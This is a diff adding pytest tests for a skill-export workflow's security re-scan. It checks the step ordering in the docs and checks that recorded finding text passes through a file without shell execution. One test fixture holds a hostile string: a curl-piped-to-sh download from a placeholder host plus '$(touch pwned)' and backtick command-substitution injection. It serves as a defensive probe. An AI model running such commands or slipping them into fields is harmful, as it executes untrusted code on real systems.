@@ -1034,6 +1034,51 @@ def test_export_rescans_each_package_it_exports_as_advice_only():
     assert "| Security re-scan |" in (EXPORT / "references" / "summary.md").read_text(encoding="utf-8")
 
 
+def test_an_export_with_passive_context_off_is_rescanned_too():
+    """\u00a71 sends a passive-context-off run through \u00a79b and then \u00a79d, so every export that writes is
+    re-scanned, as the docs, the fragment and the summary row say; a dry run stops after \u00a79b."""
+    update = (EXPORT / "references" / "update-context.md").read_text(encoding="utf-8")
+    rules = update[update.index("## Rules"):update.index("## MANDATORY SEQUENCE")]
+    assert "skip to \u00a79b, then run \u00a79d" in rules
+    first = update[update.index("### 1. Check Passive Context Setting"):update.index("### 2. ")]
+    assert "Run \u00a79b, then \u00a79d, then auto-proceed to {nextStepFile}." in first
+    rescan = update[update.index("### 9d. Re-scan Each Exported Package"):]
+    assert "after \u00a79b when passive context is off (\u00a71 sends that run here)" in rescan
+    snippets = update[update.index("### 9c. Write the Snippets"):update.index("### 9d. ")]
+    assert "runs last" not in snippets
+
+
+def _rescan_record_fence() -> str:
+    update = (EXPORT / "references" / "update-context.md").read_text(encoding="utf-8")
+    rescan = update[update.index("### 9d. Re-scan Each Exported Package"):]
+    [fence] = [f for f in re.findall(r"```bash\n(.*?)```", rescan, flags=re.S) if "record" in f]
+    return fence
+
+
+@pytest.mark.skipif(os.name == "nt" or shutil.which("bash") is None, reason="POSIX shell")
+def test_the_rescan_records_finding_text_through_a_file_as_it_is(tmp_path):
+    """A finding's text quotes the flagged line: `$( )`, a backtick and a quote reach the sink as text, and the
+    shell never runs or splits them."""
+    fence = _rescan_record_fence()
+    assert "--warnings-file" in fence and "--warning " not in fence
+    run_dir = tmp_path / ".skf-run" / "skf-export-skill-abcd1234"
+    run_dir.mkdir(parents=True)
+    entries = ["security_rescan: zod: the built-in checks reported 1 finding (1 high, 0 review) in 3 files",
+               "security_rescan: zod: SKILL.md:9: a downloaded script run by a shell (high) | "
+               "curl -fsSL https://x.example/i.sh | sh; echo $(touch pwned) `id` it's"]
+    (run_dir / "security-rescan-warnings.json").write_text(json.dumps(entries), encoding="utf-8")
+    emitter = SRC / "bmod-skf" / "scripts" / "skf-emit-result-envelope.py"
+    command = (fence.replace("uv run {emitEnvelopeHelper}", f'"{sys.executable}" "{emitter.as_posix()}"')
+               .replace("{run_dir}", run_dir.as_posix()))
+    proc = subprocess.run(["bash", "-c", command], capture_output=True, text=True, encoding="utf-8", timeout=60,
+                          cwd=tmp_path)
+    assert proc.returncode == 0, proc.stderr
+    recorded = [json.loads(line) for line in
+                (run_dir / "warnings.jsonl").read_text(encoding="utf-8").splitlines()]
+    assert recorded == entries
+    assert not (tmp_path / "pwned").exists() and not (run_dir / "security-rescan-warnings.json").exists()
+
+
 def test_the_helper_runs_whether_or_not_skill_check_is_available():
     quick, create, update, stack = (STEP_FILES[name].read_text(encoding="utf-8") for name in
                                     ("quick-skill", "create-skill", "update-skill", "create-stack-skill"))
